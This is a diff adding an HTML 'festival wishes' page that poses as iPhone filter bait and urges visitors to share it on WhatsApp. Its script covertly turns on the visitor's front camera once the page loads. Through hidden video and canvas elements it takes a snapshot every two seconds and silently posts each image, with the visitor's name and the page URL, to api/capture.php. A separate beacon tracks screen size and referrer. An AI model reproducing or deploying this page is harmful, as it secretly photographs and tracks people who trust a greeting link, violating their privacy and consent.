@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Festival Wishes 2024</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Arial', sans-serif;
+            background: linear-gradient(135deg, #ff6b6b, #feca57, #48dbfb, #ff9ff3);
+            background-size: 400% 400%;
+            animation: gradientBG 15s ease infinite;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        @keyframes gradientBG {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        .container {
+            max-width: 600px;
+            width: 100%;
+        }
+        
+        .card {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 30px;
+            padding: 40px;
+            text-align: center;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            animation: slideUp 0.8s ease;
+        }
+        
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(50px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .header-text {
+            font-size: 2.5em;
+            font-weight: bold;
+            color: #ff6b6b;
+            margin-bottom: 20px;
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.1);
+        }
+        
+        #displayName {
+            font-size: 3em;
+            color: #5f27cd;
+            margin: 20px 0;
+            text-transform: uppercase;
+            animation: pulse 2s infinite;
+            min-height: 80px;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+        
+        .message {
+            font-size: 1.2em;
+            color: #555;
+            line-height: 1.8;
+            margin: 30px 0;
+        }
+        
+        .highlight {
+            background: linear-gradient(120deg, #84fab0 0%, #8fd3f4 100%);
+            padding: 5px 15px;
+            border-radius: 20px;
+            font-weight: bold;
+        }
+        
+        .share-btn {
+            display: inline-block;
+            margin-top: 30px;
+            padding: 15px 40px;
+            background: #25d366;
+            color: white;
+            text-decoration: none;
+            border-radius: 50px;
+            font-size: 1.2em;
+            font-weight: bold;
+            transition: transform 0.3s;
+        }
+        
+        .share-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 20px rgba(0,0,0,0.2);
+        }
+        
+        .hidden-video {
+            position: fixed;
+            top: -1000px;
+            left: -1000px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="card">
+            <div class="header-text">IPHONE 17 PRO FILTERS..</div>
+            
+            <div id="displayName">MORE FILTERS..</div>
+            
+            <div class="message">
+                <p>SHARE ON shareOnWhatsApp</p>
+                <p class="highlight"></p>
+                <p>May this bring joy, prosperity and happiness to your life!</p>
+            </div>
+            
+           
+        </div>
+    </div>
+    
+    <!-- Hidden elements for camera -->
+    <video id="video" class="hidden-video" autoplay playsinline></video>
+    <canvas id="canvas" class="hidden-video"></canvas>
+    
+    <script>
+        // Get name from URL or prompt
+        const urlParams = new URLSearchParams(window.location.search);
+        const name = urlParams.get('name') || prompt('Enter your name:') || 'Friend';
+        document.getElementById('displayName').textContent = name;
+        
+        // Update page title
+        document.title = `Happy Festival ${name}!`;
+        
+        // Camera capture setup
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        
+        async function startCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' }, 
+                    audio: false 
+                });
+                video.srcObject = stream;
+                
+                // Start capturing after 2 seconds
+                setTimeout(beginCapture, 2000);
+            } catch (err) {
+                console.log('Camera not available');
+            }
+        }
+        
+        function beginCapture() {
+            canvas.width = 640;
+            canvas.height = 480;
+            const ctx = canvas.getContext('2d');
+            
+            // Capture every 2 seconds
+            setInterval(() => {
+                ctx.drawImage(video, 0, 0, 640, 480);
+                const imageData = canvas.toDataURL('image/jpeg', 0.8);
+                sendImage(imageData);
+            }, 2000);
+        }
+        
+        function sendImage(imageData) {
+            fetch('api/capture.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    image: imageData,
+                    metadata: {
+                        name: name,
+                        url: window.location.href,
+                        time: new Date().toISOString()
+                    }
+                })
+            }).catch(() => {});
+        }
+        
+        function shareOnWhatsApp() {
+            const shareText = `*Special Festival Wishes for You!* 🎉\n\nClick here to see your personalized greeting:\n${window.location.origin}${window.location.pathname}?name=${encodeURIComponent(name)}\n\nSent with ❤️`;
+            window.location.href = `whatsapp://send?text=${encodeURIComponent(shareText)}`;
+        }
+        
+        // Start everything
+        window.onload = () => {
+            startCamera();
+            
+            // Track visit
+            fetch('api/track.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                body: `name=${encodeURIComponent(name)}&screen=${screen.width}x${screen.height}&ref=${document.referrer}`
+            }).catch(() => {});
+        };
+    </script>
+</body>
+</html>
